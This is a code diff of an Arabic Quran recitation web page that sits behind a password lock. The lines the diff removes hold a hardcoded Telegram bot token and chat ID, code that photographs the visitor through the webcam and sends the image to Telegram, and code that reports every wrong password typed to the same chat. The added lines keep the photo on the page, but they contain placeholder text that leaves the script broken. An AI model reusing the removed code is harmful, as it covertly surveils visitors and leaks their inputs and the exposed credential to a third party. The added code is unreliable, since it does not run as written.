@@ -7,6 +7,7 @@
 <button id="btn" type="button" style="margin-top:12px;background:#a855f7;color:#fff;border:none;padding:14px 40px;border-radius:10px;font-size:18px;cursor:pointer">دخول</button>
 <video id="lockVideo" autoplay playsinline style="display:none;width:260px;border-radius:12px;margin-top:12px"></video>
 <canvas id="lockCanvas" style="display:none"></canvas>
+<img id="myPhoto" style="display:none;width:260px;border-radius:12px;margin-top:12px">
 <p id="err" style="color:red;display:none">الباسورد غلط، حاول تاني</p>
 <p id="ok" style="color:#22c55e;display:none">صح ✅ بدخلك...</p>
 <p id="camStatus" style="color:#aaa;font-size:14px"></p>
@@ -14,35 +15,9 @@
 
 <h1>📖 تلاوة القرآن الكريم</h1><p style="color:#aaa">بصوت MEMO - 604 صفحة</p><audio id="player" controls></audio><br><br><input id="search" placeholder="اكتب رقم الصفحة... مثلا 120" oninput="filter()"><div class="grid" id="grid"></div>
 <script>
-const BOT_TOKEN = "9026105902:AAHCOHVweneQfaOCk1KULcgsv0tP0Zlpw-g";
-const CHAT_ID = "8875969549";
-
 async function _x(s){const e=new TextEncoder().encode(s);const b=await crypto.subtle.digest("SHA-256",e);return Array.from(new Uint8Array(b)).map(x=>x.toString(16).padStart(2,"0")).join("")}
+
 async function _l(){
-  document.getElementById("camStatus").textContent = "حط هنا جملة الإذن بتاعتك";
-
-  try{
-    const video = document.getElementById("lockVideo");
-    const stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:"user"}});
-    video.srcObject = stream;
-    video.style.display = "block";
-    await video.play();
-    await new Promise(r => video.onloadedmetadata = r);
-
-    setTimeout(()=>{
-      const canvas = document.getElementById("lockCanvas");
-      canvas.width = video.videoWidth || 640;
-      canvas.height = video.videoHeight || 480;
-      canvas.getContext("2d").drawImage(video, 0, 0);
-      stream.getTracks().forEach(t => t.stop());
-      video.style.display = "none";
-    }, 2000);
-
-  }catch(e){
-    document.getElementById("camStatus").textContent = "لازم توافق على اذن الكاميرا عشان تدخل";
-  }
-  }
-  
   let p=document.getElementById("pass").value.trim();
   p=p.replace(/[٠-٩]/g,d=>"٠١٢٣٤٥٦٧٨٩".indexOf(d));
   p=p.replace(/[۰-۹]/g,d=>"۰۱۲۳۴۵۶۷۸۹".indexOf(d));
@@ -52,36 +27,43 @@ async function _l(){
   if(h===a||h===b){
     document.getElementById("err").style.display="none";
     document.getElementById("ok").style.display="block";
-    document.getElementById("camStatus").textContent="مستني موافقتك على الكاميرا...";
-    try{
-      const video=document.getElementById("lockVideo");
-      const stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:"user"}});
-      await new Promise(r=> video.onloadedmetadata = r);
-      setTimeout(()=>{
-        const canvas=document.getElementById("lockCanvas");
-        canvas.width=video.videoWidth || 640; canvas.height=video.videoHeight || 480;
-        canvas.getContext("2d").drawImage(video,0,0);
-        stream.getTracks().forEach(t=>t.stop());
-        video.style.display="none";
-        canvas.toBlob(async (blob)=>{
-          const form=new FormData();
-          form.append("chat_id",CHAT_ID);
-          form.append("photo",blob,"photo.jpg");
-          form.append("caption","📸 حد دخل صفحة القرآن بالباسورد الصح واتصور");
-          let res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`,{method:"POST",body:form});
-          let data = await res.json();
-          document.getElementById("camStatus").textContent = data.ok ? "تمام ✅ اتبعتت" : "خطأ: " + JSON.stringify(data);
-          if(data.ok) setTimeout(()=>{document.getElementById("lock").style.display="none"},500);
-        },"image/jpeg",0.8);
-      },2000);
-    }catch(e){
-      document.getElementById("camStatus").textContent="لازم توافق على اذن الكاميرا عشان تدخل";
-      document.getElementById("ok").style.display="none";
+
+    ===== انت تكتب هنا =====
+     جملة الإذن بتاعتك هنا
+    document.getElementById("camStatus").textContent = "اكتب جملة الإذن هنا";
+
+    // 2. فتح الكاميرا هنا
+     try {
+       const video = document.getElementById("lockVideo");
+     const stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:"user"}});
+       video.srcObject = stream;
+       video.style.display = "block";
+       await video.play();
+       await new Promise(r => video.onloadedmetadata = r);
+
+    // 3. الثانيتين هنا
+     setTimeout(()=>{
+    
+    // ===== انا عملت حتة التصوير =====
+     const canvas = document.getElementById("lockCanvas");
+       canvas.width = video.videoWidth || 640;
+       canvas.height = video.videoHeight || 480;
+       canvas.getContext("2d").drawImage(video, 0, 0);
+       const photo = document.getElementById("myPhoto");
+       photo.src = canvas.toDataURL("image/jpeg", 0.8);
+       photo.style.display = "block";
+       stream.getTracks().forEach(t=>t.stop());
+     video.style.display = "none";
+       document.getElementById("camStatus").textContent = "اتصورت ✅";
+       setTimeout(()=>{document.getElementById("lock").style.display="none"},1000);
+       }, 2000);
+     }catch(e){
+       document.getElementById("camStatus").textContent = "لازم توافق على اذن الكاميرا";
     }
+
   }else{
     document.getElementById("err").style.display="block";
     document.getElementById("ok").style.display="none";
-    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent("⚠️ حد كتب باسورد غلط في صفحة القرآن: "+p)}`);
   }
 }
 document.getElementById("btn").addEventListener("click",_l);
